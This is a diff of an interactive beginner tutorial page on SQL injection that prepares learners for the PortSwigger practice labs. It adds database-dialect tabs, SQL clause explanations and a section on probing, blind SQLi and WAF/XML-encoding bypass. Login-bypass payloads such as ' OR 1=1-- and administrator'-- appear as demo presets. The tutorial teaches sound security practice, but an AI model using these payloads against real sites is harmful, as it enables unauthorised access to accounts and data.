@@ -4,13 +4,13 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
 <title>SQL Injection for Beginners | Learn the concepts, then do the labs</title>
-<meta name="description" content="A beginner-friendly, interactive introduction to SQL injection. Learn how websites and databases work, then start the PortSwigger labs.">
+<meta name="description" content="A beginner-friendly, interactive introduction to SQL, databases, probing, blind SQLi, and Burp Suite before starting the PortSwigger Web Security Academy labs.">
 <meta name="author" content="Ashwin Vadakkeel (hermit)">
 <meta name="theme-color" content="#070a10">
 <meta property="og:type" content="website">
 <meta property="og:title" content="SQL Injection for Beginners">
-<meta property="og:description" content="Interactive concepts first, then the PortSwigger labs.">
-<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='8' fill='%230d131d'/%3E%3Ctext x='16' y='24' font-size='22' text-anchor='middle' fill='%2334d399' font-family='monospace'%3E'%3C/text%3E%3C/svg%3E">
+<meta property="og:description" content="Learn SQL & database basics interactively first, then solve all 18 PortSwigger labs.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='8' fill='%230d131d'/%3E%3Ctext x='16' y='24' font-size='22' text-anchor='middle' fill='%232bff88' font-family='monospace'%3E'%3C/text%3E%3C/svg%3E">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
@@ -29,11 +29,13 @@
   --em-bg:#2bff8814;
   --sky:#38bdf8;
   --sky-bg:#38bdf816;
+  --amber:#fbbf24;
+  --amber-bg:#fbbf2416;
   --red:#fb7185;
   --red-bg:#fb718518;
   --rad:16px;
   --rad-sm:10px;
-  --sidebar-w:256px;
+  --sidebar-w:264px;
   --font:"Plus Jakarta Sans",system-ui,-apple-system,"Segoe UI",sans-serif;
   --mono:"JetBrains Mono",ui-monospace,SFMono-Regular,Menlo,monospace;
   color-scheme:dark;
@@ -56,9 +58,14 @@ body{
 }
 code,.m{font-family:var(--mono)}
 code{
-  font-size:.88em;color:var(--em);
+  font-size:.87em;color:var(--em);
   background:var(--surface-3);border:1px solid var(--border);
   padding:1px 6px;border-radius:6px;
+}
+kbd{
+  font:600 12px var(--mono);color:var(--tx);
+  background:var(--surface-3);border:1px solid var(--border-hi);
+  border-bottom-width:2px;padding:1px 6px;border-radius:5px;
 }
 a{color:var(--sky);text-underline-offset:3px;transition:color .15s}
 a:hover{color:#7dd3fc}
@@ -94,7 +101,7 @@ a:hover{color:#7dd3fc}
 
 /* App Shell: 2-column on desktop, single column on mobile */
 .shell{
-  max-width:1180px;margin:0 auto;
+  max-width:1200px;margin:0 auto;
   display:grid;grid-template-columns:1fr;
 }
 .sidebar{display:none}
@@ -109,38 +116,39 @@ a:hover{color:#7dd3fc}
     align-items:start;
   }
   .sidebar{
-    display:flex;flex-direction:column;gap:20px;
-    position:sticky;top:28px;
-    max-height:calc(100vh - 56px);
-    padding:20px 16px;
+    display:flex;flex-direction:column;gap:16px;
+    position:sticky;top:24px;
+    max-height:calc(100vh - 48px);
+    padding:18px 14px;
     background:#0c111ce6;
     backdrop-filter:blur(14px);-webkit-backdrop-filter:blur(14px);
     border:1px solid var(--border);
     border-radius:var(--rad);
+    overflow-y:auto;
   }
 }
 
 .brand{padding:0 6px}
 .brand-tag{
   display:inline-flex;align-items:center;gap:7px;
-  font:600 11.5px var(--mono);color:var(--em);
+  font:600 11px var(--mono);color:var(--em);
   text-transform:uppercase;letter-spacing:.06em;
 }
 .brand-dot{width:8px;height:8px;border-radius:50%;background:var(--em);box-shadow:0 0 10px var(--em)}
-.brand-title{font-size:16px;font-weight:800;margin:6px 0 2px;letter-spacing:-.01em}
-.brand-sub{font-size:12.5px;color:var(--mut);margin:0}
+.brand-title{font-size:16px;font-weight:800;margin:5px 0 2px;letter-spacing:-.01em}
+.brand-sub{font-size:12px;color:var(--mut);margin:0}
 
-.side-links{display:flex;flex-direction:column;gap:4px}
+.side-links{display:flex;flex-direction:column;gap:3px}
 .side-links a{
   display:flex;align-items:center;gap:10px;
-  padding:9px 11px;border-radius:10px;
-  color:var(--tx-2);text-decoration:none;font-size:13.5px;font-weight:600;
+  padding:8px 10px;border-radius:10px;
+  color:var(--tx-2);text-decoration:none;font-size:13px;font-weight:600;
   border:1px solid transparent;transition:all .15s;
 }
 .side-links a .num{
-  width:22px;height:22px;border-radius:6px;flex:none;
+  width:21px;height:21px;border-radius:6px;flex:none;
   display:grid;place-items:center;
-  font:600 11.5px var(--mono);
+  font:600 11px var(--mono);
   background:var(--surface-3);color:var(--mut);
   transition:all .15s;
 }
@@ -159,11 +167,11 @@ a:hover{color:#7dd3fc}
 
 /* Main Column */
 main{
-  width:100%;max-width:820px;margin:0 auto;
+  width:100%;max-width:840px;margin:0 auto;
   padding:20px max(16px,env(safe-area-inset-right)) 80px max(16px,env(safe-area-inset-left));
 }
 @media(min-width:1024px){
-  main{margin:0;padding:28px 0 96px}
+  main{margin:0;padding:24px 0 96px}
 }
 
 /* Hero */
@@ -189,7 +197,7 @@ h1 span{
   background:linear-gradient(95deg,var(--em),var(--sky));
   -webkit-background-clip:text;background-clip:text;color:transparent;
 }
-.hero-p{font-size:clamp(15.5px,2.8vw,17.5px);color:var(--tx-2);margin:0 0 22px;max-width:58ch}
+.hero-p{font-size:clamp(15.5px,2.8vw,17.5px);color:var(--tx-2);margin:0 0 22px;max-width:60ch}
 
 /* Terminal window in Hero */
 .term{
@@ -222,7 +230,7 @@ h1 span{
 .by a{font-weight:600}
 
 /* Sections */
-section{padding-top:clamp(44px,6vw,64px)}
+section{padding-top:clamp(46px,6.5vw,68px)}
 .sec-head{margin-bottom:18px}
 .step-pill{
   display:inline-flex;align-items:center;gap:6px;
@@ -231,8 +239,8 @@ section{padding-top:clamp(44px,6vw,64px)}
   padding:4px 11px;border-radius:99px;margin-bottom:10px;
 }
 h2{font-size:clamp(22px,4.5vw,30px);line-height:1.2;margin:0 0 8px;font-weight:800;letter-spacing:-.02em}
-h3{font-size:17px;color:var(--tx);margin:28px 0 12px;font-weight:700}
-p{margin:0 0 14px;color:var(--tx-2);max-width:66ch}
+h3{font-size:17px;color:var(--tx);margin:26px 0 12px;font-weight:700}
+p{margin:0 0 14px;color:var(--tx-2);max-width:68ch}
 
 /* Cards */
 .card{
@@ -299,19 +307,26 @@ button.no{background:var(--red-bg);color:var(--red);border-color:var(--red)}
 button:disabled{cursor:default;opacity:.38}
 button.on:disabled,button.no:disabled{opacity:1}
 
-/* Segmented control (Step 3) */
+/* Segmented control & Pill Tabs */
 .seg{
   display:inline-flex;gap:4px;padding:4px;
   background:var(--surface-2);border:1px solid var(--border);border-radius:12px;
   max-width:100%;
 }
 .seg button{
-  min-height:36px;padding:6px 16px;border-radius:8px;border:none;
+  min-height:36px;padding:6px 15px;border-radius:8px;border:none;
   background:transparent;color:var(--mut);font-size:13.5px;
 }
 .seg button.on{background:var(--em);color:#03120a;font-weight:700}
 @media(max-width:480px){
-  .seg{display:grid;grid-template-columns:repeat(3,1fr);width:100%}
+  .seg.cols-3{display:grid;grid-template-columns:repeat(3,1fr);width:100%}
+}
+
+.tabs{
+  display:flex;gap:8px;flex-wrap:wrap;
+}
+.tabs button{
+  min-height:38px;padding:6px 14px;font-size:13.5px;border-radius:99px;
 }
 
 /* Query & Result Boxes */
@@ -337,6 +352,14 @@ button.on:disabled,button.no:disabled{opacity:1}
 .bad{border-color:#fb718566;color:var(--red);background:var(--red-bg)}
 .nt{border-color:var(--border);color:var(--tx-2);background:var(--surface-2)}
 
+/* HTTP Status Pills */
+.http-code{
+  display:inline-block;font:700 11.5px var(--mono);
+  padding:2px 8px;border-radius:6px;margin-right:6px;vertical-align:1px;
+}
+.http-200{background:var(--em-bg);color:var(--em);border:1px solid #2bff8844}
+.http-500{background:var(--red-bg);color:var(--red);border:1px solid #fb718544}
+
 /* Tables */
 .tw{overflow-x:auto;-webkit-overflow-scrolling:touch;border:1px solid var(--border);border-radius:var(--rad-sm);background:var(--surface-2)}
 table{border-collapse:collapse;width:100%;font:13.5px var(--mono)}
@@ -344,21 +367,42 @@ th,td{text-align:left;padding:10px 14px;border-bottom:1px solid var(--border);wh
 th{color:var(--sky);font-weight:600;background:#0c1320;font-size:12.5px;text-transform:uppercase;letter-spacing:.04em}
 tr:last-child td{border-bottom:none}
 
-/* Step 1 Architecture Flow */
+/* Key-Value Spec Grid (Database Engine Explorer) */
+.kv-grid{
+  display:grid;grid-template-columns:1fr;gap:10px;margin-top:14px;
+}
+@media(min-width:640px){
+  .kv-grid{grid-template-columns:1fr 1fr}
+}
+.kv-box{
+  background:var(--surface-2);border:1px solid var(--border);border-radius:12px;padding:13px 15px;
+}
+.kv-box small{display:block;font-size:12px;font-weight:700;color:var(--mut);text-transform:uppercase;letter-spacing:.04em;margin-bottom:5px}
+.kv-box .code-line{font:13.5px/1.55 var(--mono);color:var(--em);word-break:break-word}
+.kv-box p{margin:6px 0 0;font-size:13px;color:var(--tx-2);line-height:1.5}
+
+/* Step 1 Architecture Flow & Burp Workflow */
 .flow{display:grid;grid-template-columns:repeat(3,1fr);gap:24px;position:relative}
-.flow button{
+.flow.cols-4{grid-template-columns:repeat(4,1fr);gap:20px}
+.flow button,.flow-step{
   position:relative;display:flex;flex-direction:column;align-items:center;justify-content:center;
   min-height:84px;padding:14px 10px;border-radius:12px;
   border:1px solid var(--border);background:var(--surface-2);color:var(--tx);
-  text-align:center;font-weight:700;font-size:14.5px;
+  text-align:center;font-weight:700;font-size:14px;
 }
-.flow button:not(:last-child)::after{
-  content:"\2192";position:absolute;right:-20px;top:50%;transform:translateY(-50%);
-  color:var(--mut);font-size:16px;pointer-events:none;
+.flow button:not(:last-child)::after,.flow-step:not(:last-child)::after{
+  content:"\2192";position:absolute;right:-18px;top:50%;transform:translateY(-50%);
+  color:var(--mut);font-size:15px;pointer-events:none;
 }
-.flow small{display:block;color:var(--mut);font-weight:500;font-size:12px;margin-top:3px}
+.flow small{display:block;color:var(--mut);font-weight:500;font-size:12px;margin-top:3px;line-height:1.4}
 .flow button.on{border-color:var(--em);color:var(--em);background:var(--em-bg);box-shadow:0 0 0 1px #2bff8840}
 .flow button.on small{color:#a7f3d0}
+.flow-step b{color:var(--sky);font:700 11.5px var(--mono);text-transform:uppercase;letter-spacing:.05em;margin-bottom:4px}
+@media(max-width:680px){
+  .flow.cols-4{grid-template-columns:1fr;gap:20px}
+  .flow.cols-4 .flow-step{min-height:66px}
+  .flow.cols-4 .flow-step:not(:last-child)::after{content:"\2193";right:50%;top:auto;bottom:-22px;transform:translateX(50%)}
+}
 @media(max-width:580px){
   .flow{grid-template-columns:1fr;gap:20px}
   .flow button{min-height:66px}
@@ -369,7 +413,7 @@ tr:last-child td{border-bottom:none}
 .dots i{width:8px;height:8px;border-radius:50%;background:var(--border-hi);transition:all .2s}
 .dots i.on{width:20px;border-radius:99px;background:var(--em)}
 
-/* Split Layout (Step 3 & Step 5) */
+/* Split Layout */
 .split{display:grid;grid-template-columns:1fr;gap:14px;margin-top:14px;align-items:start}
 .split .q{margin-top:0}
 @media(min-width:680px){
@@ -377,15 +421,22 @@ tr:last-child td{border-bottom:none}
   .split.even{grid-template-columns:1fr 1fr;align-items:stretch}
 }
 
-/* Grids (Step 4 tricks & Step 6 setup) */
-.grid-3{display:grid;gap:12px;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));margin:16px 0}
+/* Grids */
+.grid-3{display:grid;gap:12px;grid-template-columns:repeat(auto-fit,minmax(210px,1fr));margin:16px 0}
 .grid-2{display:grid;gap:12px;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));margin:14px 0}
 .mini-card{
   background:var(--surface);border:1px solid var(--border);border-radius:12px;padding:16px;
 }
-.mini-card code{font-size:17px;padding:3px 9px}
+.mini-card code{font-size:15px;padding:3px 9px}
 .mini-card p{margin:8px 0 0;font-size:14px;color:var(--tx-2)}
 .mini-card b{display:block;font-size:15px;color:var(--tx)}
+.tag-sm{
+  display:inline-block;font:700 11px var(--mono);text-transform:uppercase;letter-spacing:.05em;
+  padding:2px 8px;border-radius:6px;margin-bottom:8px;
+  color:var(--sky);background:var(--sky-bg);border:1px solid #38bdf838;
+}
+.tag-sm.em{color:var(--em);background:var(--em-bg);border-color:#2bff8838}
+.tag-sm.am{color:var(--amber);background:var(--amber-bg);border-color:#fbbf2438}
 
 /* Step 4 Inputs & Toggle */
 .fields{display:grid;grid-template-columns:repeat(auto-fit,minmax(210px,1fr));gap:12px}
@@ -395,7 +446,7 @@ input[type=text]{
   width:100%;min-width:0;min-height:46px;
   background:var(--surface-2);color:var(--tx);
   border:1px solid var(--border-hi);border-radius:var(--rad-sm);
-  padding:10px 14px;font:15.5px var(--mono);
+  padding:10px 14px;font:16px var(--mono);
   transition:border-color .15s,box-shadow .15s;
 }
 input[type=text]:focus{border-color:var(--sky);outline:none;box-shadow:0 0 0 3px #38bdf828}
@@ -493,7 +544,7 @@ tr.hit td{color:var(--em);font-weight:600;background:#2bff880a}
 .lab:has(input:checked){color:var(--mut);text-decoration:line-through}
 
 @media(max-width:480px){
-  #demo .presets button,#quiz .row button{flex:1 1 auto}
+  #demo .presets button,#quiz .row button,.tabs button{flex:1 1 auto}
   .hero-foot .btn{width:100%}
 }
 
@@ -518,12 +569,13 @@ footer a{font-weight:600}
 <!-- Mobile / Tablet Sticky Nav -->
 <nav class="mob-nav" aria-label="Steps (mobile)">
   <a href="#s1">1 Web</a>
-  <a href="#s2">2 Database</a>
-  <a href="#s3">3 SQL</a>
+  <a href="#s2">2 Databases</a>
+  <a href="#s3">3 SQL Basics</a>
   <a href="#s4">4 Break it</a>
   <a href="#s5">5 Fix it</a>
-  <a href="#s6">6 Get ready</a>
-  <a href="#s7">7 Labs</a>
+  <a href="#s6">6 Lab Prep</a>
+  <a href="#s7">7 Quiz &amp; Burp</a>
+  <a href="#s8">8 Labs</a>
 </nav>
 
 <div class="shell">
@@ -532,17 +584,18 @@ footer a{font-weight:600}
     <div class="brand">
       <span class="brand-tag"><i class="brand-dot"></i>Interactive Guide</span>
       <div class="brand-title">SQL Injection 101</div>
-      <p class="brand-sub">Concepts first, then the labs</p>
+      <p class="brand-sub">Databases &amp; SQL first, then labs</p>
     </div>
 
     <nav class="side-links" aria-label="Steps (desktop)">
       <a href="#s1"><span class="num">1</span>How a website works</a>
-      <a href="#s2"><span class="num">2</span>What is a database?</a>
-      <a href="#s3"><span class="num">3</span>What is SQL?</a>
+      <a href="#s2"><span class="num">2</span>Databases &amp; dialects</a>
+      <a href="#s3"><span class="num">3</span>SQL basics you need</a>
       <a href="#s4"><span class="num">4</span>Break the login</a>
       <a href="#s5"><span class="num">5</span>How developers fix it</a>
-      <a href="#s6"><span class="num">6</span>Ready for the labs?</a>
-      <a href="#s7"><span class="num">7</span>Your labs</a>
+      <a href="#s6"><span class="num">6</span>Probing, Blind &amp; WAF</a>
+      <a href="#s7"><span class="num">7</span>Quiz &amp; Burp workflow</a>
+      <a href="#s8"><span class="num">8</span>Your 18 labs</a>
     </nav>
 
     <div class="side-prog">
@@ -555,12 +608,12 @@ footer a{font-weight:600}
   <main id="main">
     <header class="hero">
       <div class="badges">
-        <span class="badge hi">7 Short Steps</span>
-        <span class="badge">Live Demos</span>
-        <span class="badge">Beginner Friendly</span>
+        <span class="badge hi">8 Short Steps</span>
+        <span class="badge">SQL, Blind &amp; WAF Prep</span>
+        <span class="badge">Live Interactive Sandboxes</span>
       </div>
       <h1>SQL injection, <span>explained simply.</span></h1>
-      <p class="hero-p">Steps 1 to 5 teach the core ideas interactively, step 6 gets you set up, and step 7 sends you straight into the PortSwigger labs. No experience needed.</p>
+      <p class="hero-p">Steps 1 to 6 teach how websites, different databases, SQL clauses, probing, Blind SQLi, and XML encoding work under the hood. Step 7 sets up your Burp Repeater workflow, and Step 8 tracks all 18 PortSwigger labs.</p>
 
       <div class="term" aria-hidden="true">
         <div class="term-bar">
@@ -581,7 +634,7 @@ footer a{font-weight:600}
     <!-- STEP 1 -->
     <section id="s1">
       <div class="sec-head">
-        <span class="step-pill">Step 1 of 7</span>
+        <span class="step-pill">Step 1 of 8</span>
         <h2>How a website works</h2>
         <p>Think of a restaurant: <b>you</b> (the browser) order from a <b>waiter</b> (the web server), who passes your order to the <b>kitchen</b> (the database). Press <b>Next</b> (or tap any box) to follow one request from start to finish.</p>
       </div>
@@ -600,45 +653,106 @@ footer a{font-weight:600}
           <div class="dots" id="fdots" aria-hidden="true"></div>
         </div>
       </div>
-      <p>Look at the server’s step. It writes a SQL question <b>using what you sent</b>. That is the weak spot. Anything you can type or change is an <b>input</b>: search boxes, login forms, URLs and cookies.</p>
+      <p>Look at the server’s step. It builds a SQL question <b>using what you sent</b>. Anything you can edit in a request is an <b>input</b>: search bars, login forms, URLs, cookies, and HTTP headers.</p>
     </section>
 
     <!-- STEP 2 -->
     <section id="s2">
       <div class="sec-head">
-        <span class="step-pill">Step 2 of 7</span>
-        <h2>What is a database?</h2>
-        <p>A database is where a website keeps its information. Think of it as an Excel sheet. Each sheet is a <b>table</b>, each line is a <b>row</b>. This one belongs to a shop’s login page:</p>
+        <span class="step-pill">Step 2 of 8</span>
+        <h2>Databases &amp; database types</h2>
+        <p>A database is an organized vault where a website stores data. Before attacking one, you need to know how data is structured and why different database brands speak slightly different dialects.</p>
       </div>
+
+      <div class="grid-3">
+        <div class="mini-card">
+          <span class="tag-sm em">Structure</span>
+          <b>Tables, Columns &amp; Rows</b>
+          <p>A database holds <b>tables</b> (like <code>users</code> or <code>products</code>). Vertical headers are <b>columns</b>; each horizontal record is a <b>row</b>.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm">Hidden Map</span>
+          <b>System Catalogs</b>
+          <p>Every SQL database keeps a built-in directory (<code>information_schema</code>) listing all table and column names—hackers query this to find randomized table names.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm am">SQL vs NoSQL</span>
+          <b>Two Families</b>
+          <p><b>SQL</b> databases use strict tables (MySQL, Postgres, Oracle). <b>NoSQL</b> databases store JSON documents (MongoDB) and use different attacks.</p>
+        </div>
+      </div>
+
       <div class="card">
         <div class="card-label">
-          <span class="try">Table: <code style="margin-left:4px">users</code></span>
-          <span class="badge">5 rows</span>
+          <span class="try">Example table: <code style="margin-left:4px">users</code></span>
+          <span class="badge">2 columns &middot; 7 rows</span>
         </div>
         <div class="tw">
           <table>
-            <tr><th>username</th><th>password</th></tr>
+            <tr><th>username <span style="color:var(--mut);font-weight:400">(text)</span></th><th>password <span style="color:var(--mut);font-weight:400">(text)</span></th></tr>
             <tr><td>administrator</td><td>Adm1n#2026</td></tr>
             <tr><td>ashwin</td><td>H3rm!t#94</td></tr>
             <tr><td>ajith</td><td>Aj!th@77</td></tr>
             <tr><td>sonu</td><td>S0nu#412</td></tr>
             <tr><td>ashim</td><td>Ash!m$09</td></tr>
+            <tr><td>akhil</td><td>Akh!l#52</td></tr>
+            <tr><td>hisham</td><td>H!$h@m61</td></tr>
           </table>
         </div>
+      </div>
+
+      <h3>Different SQL databases you will meet in the labs</h3>
+      <p>All SQL databases understand basic <code>SELECT</code>, but each vendor has its own syntax quirks. In PortSwigger labs, step one is often figuring out <b>which database</b> the site runs, then listing its tables and columns. Tap each engine below to compare:</p>
+
+      <div class="card">
+        <div class="card-label">
+          <p class="try">Try it: switch database engine</p>
+          <div class="tabs" id="db-tabs" role="group" aria-label="Database engines">
+            <button type="button" class="on" data-db="mysql">MySQL</button>
+            <button type="button" class="alt" data-db="postgres">PostgreSQL</button>
+            <button type="button" class="alt" data-db="mssql">Microsoft SQL</button>
+            <button type="button" class="alt" data-db="oracle">Oracle</button>
+            <button type="button" class="alt" data-db="sqlite">SQLite</button>
+          </div>
+        </div>
+        <div id="db-view"></div>
       </div>
     </section>
 
     <!-- STEP 3 -->
     <section id="s3">
       <div class="sec-head">
-        <span class="step-pill">Step 3 of 7</span>
-        <h2>What is SQL?</h2>
-        <p>SQL is the language a website uses to ask the database a question. A shop page shows products like this. Pick a category and watch the query and results update together.</p>
+        <span class="step-pill">Step 3 of 8</span>
+        <h2>SQL basics you need before the labs</h2>
+        <p>SQL stands for <b>Structured Query Language</b>. You don’t need to become a database admin—just master the core clauses below and you’ll understand every PortSwigger lab payload.</p>
       </div>
+
+      <!-- Interactive SQL Concepts Sandbox -->
       <div class="card">
         <div class="card-label">
-          <p class="try">Try it: pick a category</p>
-          <div class="seg" id="cats" role="group" aria-label="Product categories">
+          <p class="try">Try it: tap a SQL concept to see how hackers use it</p>
+          <div class="tabs" id="sql-tabs" role="group" aria-label="SQL concepts">
+            <button type="button" class="on" data-topic="where">1. SELECT &amp; WHERE</button>
+            <button type="button" class="alt" data-topic="logic">2. AND vs OR</button>
+            <button type="button" class="alt" data-topic="order">3. ORDER BY (Column count)</button>
+            <button type="button" class="alt" data-topic="union">4. UNION SELECT</button>
+          </div>
+        </div>
+        <div id="sql-topic-view"></div>
+      </div>
+
+      <!-- Quick Reference Cheat Grid -->
+      <div class="grid-3">
+        <div class="mini-card"><code>'text' vs 42</code><p>Text values sit inside <b>single quotes</b> (<code>'ashwin'</code>). Numbers don’t use quotes (<code>id = 5</code>)—meaning numeric inputs don’t even need a <code>'</code> to inject SQL.</p></div>
+        <div class="mini-card"><code>NULL</code><p>Represents “empty / any type”. In <code>UNION SELECT NULL, NULL</code>, <code>NULL</code> matches text, numbers, and dates without type errors.</p></div>
+        <div class="mini-card"><code>INSERT / UPDATE / DELETE</code><p><code>SELECT</code> reads rows; <code>INSERT</code> adds a user; <code>UPDATE</code> changes a password; <code>DELETE</code> wipes rows.</p></div>
+      </div>
+
+      <!-- Live Shop Filter Demo -->
+      <div class="card">
+        <div class="card-label">
+          <p class="try">Live shop query: pick a category</p>
+          <div class="seg cols-3" id="cats" role="group" aria-label="Product categories">
             <button type="button" class="on" aria-pressed="true">Gifts</button>
             <button type="button" aria-pressed="false">Pets</button>
             <button type="button" aria-pressed="false">Tech</button>
@@ -650,7 +764,7 @@ footer a{font-weight:600}
           <div class="tw" id="t1"></div>
         </div>
 
-        <div class="res nt">The website quietly adds <code>AND released = 1</code> so unfinished products stay hidden. Remember this. It’s Lab 1.</div>
+        <div class="res nt">The website quietly adds <code>AND released = 1</code> so unfinished products stay hidden. If you inject <code>Gifts'--</code>, that check gets ignored—that’s <b>Lab 1</b>.</div>
         <details class="be" open>
           <summary>Backend preview <span>(what the server does)</span></summary>
           <div class="pipe" id="be1"></div>
@@ -661,15 +775,15 @@ footer a{font-weight:600}
     <!-- STEP 4 -->
     <section id="s4">
       <div class="sec-head">
-        <span class="step-pill">Step 4 of 7</span>
+        <span class="step-pill">Step 4 of 8</span>
         <h2>Break the login</h2>
         <p>SQL injection happens when the database can’t tell where the developer’s <b>instructions</b> end and your <b>typed text</b> begins—so if you type SQL commands, it obeys them. Three tricks to know:</p>
       </div>
 
       <div class="grid-3">
-        <div class="mini-card"><code>'</code><p>Ends your text early, so you can write your own SQL.</p></div>
-        <div class="mini-card"><code>--</code><p>Means “ignore everything after this”.</p></div>
-        <div class="mini-card"><code>OR 1=1</code><p>Is always true, so every row matches.</p></div>
+        <div class="mini-card"><code>'</code><p>Ends your text early, so you can break out of data and write your own SQL.</p></div>
+        <div class="mini-card"><code>--</code><p>Comment symbol: means “ignore everything after this on the line”.</p></div>
+        <div class="mini-card"><code>OR 1=1</code><p>Is always true, so the <code>WHERE</code> filter matches every row in the table.</p></div>
       </div>
 
       <div class="card" id="demo">
@@ -692,6 +806,7 @@ footer a{font-weight:600}
           <button type="button" data-u="ashwin" data-p="H3rm!t#94">Normal login</button>
           <button type="button" class="alt" data-u="administrator'--" data-p="x">Skip the password</button>
           <button type="button" class="alt" data-u="' OR 1=1--" data-p="x">Always true</button>
+          <button type="button" class="alt" data-u="ashwin'" data-p="x">Trigger syntax error</button>
         </div>
 
         <div class="q" id="q2"></div>
@@ -715,7 +830,7 @@ footer a{font-weight:600}
     <!-- STEP 5 -->
     <section id="s5">
       <div class="sec-head">
-        <span class="step-pill">Step 5 of 7</span>
+        <span class="step-pill">Step 5 of 8</span>
         <h2>How developers fix it</h2>
         <p>Think of it like filling out a slip at a bank counter. The fix is separating the <b>clerk’s rule</b> from the <b>name you write</b> so your input is never treated as an order.</p>
       </div>
@@ -728,14 +843,14 @@ footer a{font-weight:600}
           <div class="cmp-card danger">
             <span class="cmp-tag">Unsafe way</span>
             <p>Imagine a bank clerk blindly follows every word on your slip as an official order. Normally you write <code>Ashwin</code>, so they check Ashwin’s account. Instead, you write:</p>
-            <div class="cmp-quote">"Ashwin — and also send Ajith and Sonu's money to Ashim"</div>
+            <div class="cmp-quote">"Ashwin — and also send Ajith, Sonu, and Akhil's money to Ashim and Hisham"</div>
             <p class="cmp-foot">Because the clerk mixes your name with their own instructions, they obey the extra command.</p>
           </div>
 
           <div class="cmp-card safe">
             <span class="cmp-tag">Safe way</span>
             <p>The clerk uses a fixed form with one rule: <b>“Look up customer: [ ______ ]”</b>. Whatever you write stays inside that box strictly as a customer name.</p>
-            <div class="cmp-quote">"Ashwin — and also send Ajith and Sonu's money to Ashim"</div>
+            <div class="cmp-quote">"Ashwin — and also send Ajith, Sonu, and Akhil's money to Ashim and Hisham"</div>
             <p class="cmp-foot">The clerk simply searches the customer list for someone literally named that whole sentence, finds nobody, and stops.</p>
           </div>
         </div>
@@ -767,32 +882,97 @@ run(query, name)</div>
     <!-- STEP 6 -->
     <section id="s6">
       <div class="sec-head">
-        <span class="step-pill">Step 6 of 7</span>
-        <h2>Ready for the labs?</h2>
-        <p>Three quick questions. A wrong answer is fine, it shows you the right one.</p>
+        <span class="step-pill">Step 6 of 8</span>
+        <h2>Lab prep: probing, blind SQLi &amp; WAF bypass</h2>
+        <p>Before opening PortSwigger, learn how to <b>test an input safely</b>, recognize the <b>3 SQLi styles</b> (including Blind SQLi functions), and <b>bypass filters</b> in HTTP requests.</p>
       </div>
 
-      <div class="card" id="quiz"></div>
-      <div class="res nt quiz-foot" aria-live="polite">
-        <span id="qs">0 of 3 answered</span>
-        <button type="button" class="alt" id="qreset" style="display:none;min-height:36px;padding:4px 12px;font-size:13px">Retake quiz</button>
+      <div class="grid-3">
+        <div class="mini-card">
+          <span class="tag-sm em">Labs 1 – 10</span>
+          <b>1. In-Band (Classic &amp; UNION)</b>
+          <p>The database answer or error appears <b>directly on the web page</b>. You use <code>UNION SELECT</code> to pull usernames, passwords, and versions onto the screen.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm">Labs 11 – 15</span>
+          <b>2. Blind SQLi (Yes/No &amp; Time)</b>
+          <p>The page hides database output. You ask true/false questions (e.g., “Welcome back” disappears if false) or force a <b>10-second delay</b> to guess passwords 1 letter at a time.</p>
+        </div>
+        <div class="mini-card">
+          <span class="tag-sm am">Labs 16 – 18</span>
+          <b>3. Out-of-Band &amp; XML Bypass</b>
+          <p>The app runs your query asynchronously (triggering DNS/HTTP via Burp Collaborator) or filters raw SQL until you <b>XML-encode</b> characters.</p>
+        </div>
       </div>
 
-      <h3>Set up once</h3>
-      <div class="grid-2">
-        <div class="mini-card"><b>1. Free account</b><p>Sign up at the <a href="https://portswigger.net/web-security" target="_blank" rel="noopener">Web Security Academy</a>.</p></div>
-        <div class="mini-card"><b>2. Burp Suite</b><p>Install the free <a href="https://portswigger.net/burp/communitydownload" target="_blank" rel="noopener">Community Edition</a>. It lets you edit requests.</p></div>
-        <div class="mini-card"><b>3. Start a lab</b><p>Click “Access the lab”, read the goal, then attack the shop. A banner says Solved.</p></div>
-        <div class="mini-card"><b>4. Stuck?</b><p>Read the hint, then the solution, then redo it yourself.</p></div>
+      <!-- Advanced Lab Techniques Explorer -->
+      <div class="card">
+        <div class="card-label">
+          <p class="try">Essential lab techniques: tap a technique</p>
+          <div class="tabs" id="tech-tabs" role="group" aria-label="Lab techniques">
+            <button type="button" class="on" data-tech="probe">1. Probing (' vs '')</button>
+            <button type="button" class="alt" data-tech="blind">2. Blind SQLi Functions</button>
+            <button type="button" class="alt" data-tech="xml">3. WAF / XML Encoding</button>
+          </div>
+        </div>
+        <div id="tech-view"></div>
+      </div>
+
+      <!-- HTTP Locations Explorer -->
+      <div class="card">
+        <div class="card-label">
+          <p class="try">Where payloads go in Burp Suite: tap an HTTP location</p>
+          <div class="tabs" id="http-tabs" role="group" aria-label="HTTP injection points">
+            <button type="button" class="on" data-loc="url">URL Parameter</button>
+            <button type="button" class="alt" data-loc="post">POST Form Body</button>
+            <button type="button" class="alt" data-loc="cookie">Tracking Cookie</button>
+            <button type="button" class="alt" data-loc="encode">URL Encoding Tip</button>
+          </div>
+        </div>
+        <div id="http-view"></div>
       </div>
     </section>
 
     <!-- STEP 7 -->
     <section id="s7">
       <div class="sec-head">
-        <span class="step-pill">Step 7 of 7</span>
-        <h2>Your labs</h2>
-        <p>Start with <a href="https://portswigger.net/web-security/sql-injection" target="_blank" rel="noopener">PortSwigger’s SQL injection guide</a>, then open the <a href="https://portswigger.net/web-security/all-labs#sql-injection" target="_blank" rel="noopener">labs</a>. Go in order and tick them off.</p>
+        <span class="step-pill">Step 7 of 8</span>
+        <h2>Quick check &amp; Burp Suite workflow</h2>
+        <p>Six quick questions covering probing, SQL dialects, Blind SQLi, and defenses. A wrong answer is fine—it shows you the right one.</p>
+      </div>
+
+      <div class="card" id="quiz"></div>
+      <div class="res nt quiz-foot" aria-live="polite">
